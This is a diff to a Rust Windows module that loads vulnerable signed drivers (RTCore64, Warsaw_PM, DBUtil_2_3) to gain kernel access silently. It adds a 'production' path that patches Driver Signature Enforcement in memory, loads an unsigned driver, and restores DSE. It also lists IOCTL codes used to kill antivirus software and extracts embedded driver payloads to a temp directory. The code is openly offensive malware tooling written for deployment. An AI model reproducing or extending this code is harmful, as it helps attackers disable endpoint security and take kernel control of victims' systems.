@@ -1,6 +1,14 @@
 #![cfg(target_os = "windows")]
 //! # BYOVD Kernel Driver Auto-Loader — Silent Ring-0 Access
 //!
+//! Production ring-0 path (no test signing, no bcdedit):
+//! 1. Load RTCore64 (embedded or from disk)
+//! 2. Use RTCore64 to DSE-patch CI.dll in kernel memory
+//! 3. NtLoadDriver(ZtlDriver) — unsigned, works because DSE=0
+//! 4. Restore DSE immediately
+//!
+//! BYOVD fallback for kill-AV (Warsaw_PM, DBUtil_2_3) runs in parallel.
+//!
 //! Bring Your Own Vulnerable Driver — loads a legitimately-signed but
 //! exploitable kernel driver to gain ring-0 access without UAC prompt.
 //!
@@ -47,14 +55,7 @@ struct ByovdDriver {
 /// Available BYOVD drivers in fallback order.
 /// Each is checked for OS compatibility before loading.
 const BYOVD_DRIVERS: &[ByovdDriver] = &[
-    ByovdDriver {
-        name: "Warsaw_PM (GbpSv.sys)",
-        device_path: "\\\\.\\Warsaw_PM",
-        service_name: "Warsaw_PM",
-        kill_ioctl: 0x22201C,
-        min_build: 7600,      // Windows 7+
-        max_build: u32::MAX,  // All versions
-    },
+    // RTCore64 FIRST — dual purpose: DSE-patch (mem R/W) + kill-AV
     ByovdDriver {
         name: "RTCore64 (MSI Afterburner)",
         device_path: "\\\\.\\RTCore64",
@@ -63,13 +64,23 @@ const BYOVD_DRIVERS: &[ByovdDriver] = &[
         min_build: 7600,
         max_build: 22621,     // Blocked on Windows 11 23H2+ by HVCI
     },
+    // Warsaw_PM — kill-AV (no mem R/W)
+    ByovdDriver {
+        name: "Warsaw_PM (GbpSv.sys)",
+        device_path: "\\\\.\\Warsaw_PM",
+        service_name: "Warsaw_PM",
+        kill_ioctl: 0x22201C,
+        min_build: 7600,
+        max_build: u32::MAX,
+    },
+    // DBUtil — alternate mem R/W for DSE patch
     ByovdDriver {
         name: "DBUtil_2_3 (Dell BIOS)",
         device_path: "\\\\.\\DBUtil_2_3",
         service_name: "DBUtil_2_3",
         kill_ioctl: 0x9B0C1EC8,
         min_build: 7600,
-        max_build: 22000,     // Blocked on Windows 11 22H2+
+        max_build: 22000,
     },
 ];
 
@@ -214,8 +225,47 @@ fn extract_driver_payload(driver: &ByovdDriver) -> Result<PathBuf, String> {
     Ok(path)
 }
 
-/// Find the driver source file (embedded or from the build directory).
+/// Load RTCore64 + then DSE-bypass to load ZtlDriver unsigned.
+/// This is the PRODUCTION path — no test signing, no bcdedit.
+pub async fn load_with_dse_bypass() -> Result<(), String> {
+    use crate::kernel::dse_bypass;
+    use crate::kernel::nt_loader;
+
+    // Step 1: Ensure RTCore64 is loaded (mem R/W capability)
+    let rtcore = BYOVD_DRIVERS.iter().find(|d| d.service_name == "RTCore64")
+        .ok_or("RTCore64 not in driver list")?;
+
+    if try_open_device(rtcore.device_path).is_err() {
+        info!("[byovd] Loading RTCore64 for DSE bypass...");
+        load_single_driver(rtcore).await?;
+        tokio::time::sleep(std::time::Duration::from_millis(500)).await;
+
+        if try_open_device(rtcore.device_path).is_err() {
+            return Err("RTCore64 load failed — cannot do DSE bypass".into());
+        }
+    }
+    info!("[byovd] RTCore64 ready — proceeding with DSE bypass");
+
+    // Step 2: DSE patch → NtLoadDriver → restore DSE
+    dse_bypass::bypass_dse_and_load(move || async move {
+        nt_loader::load_ztl_driver().await.map(|_| ())
+    }).await
+}
+
+/// Find the driver source file — tries embedded payload first, then disk.
 fn find_driver_source(driver: &ByovdDriver) -> Result<PathBuf, String> {
+    use crate::kernel::embedded_drivers;
+
+    // ── Try embedded payload first (works on any system, no files needed) ──
+    if embedded_drivers::has_payload(driver.service_name) {
+        match embedded_drivers::extract_to_temp(driver.service_name) {
+            Ok(path) => {
+                debug!("[byovd] Extracted embedded {} to {}", driver.service_name, path.display());
+                return Ok(path);
+            }
+            Err(e) => debug!("[byovd] Embedded extract failed: {}", e),
+        }
+    }
     let exe = std::env::current_exe().unwrap_or_default();
     let exe_dir = exe.parent().unwrap_or(std::path::Path::new("."));
 
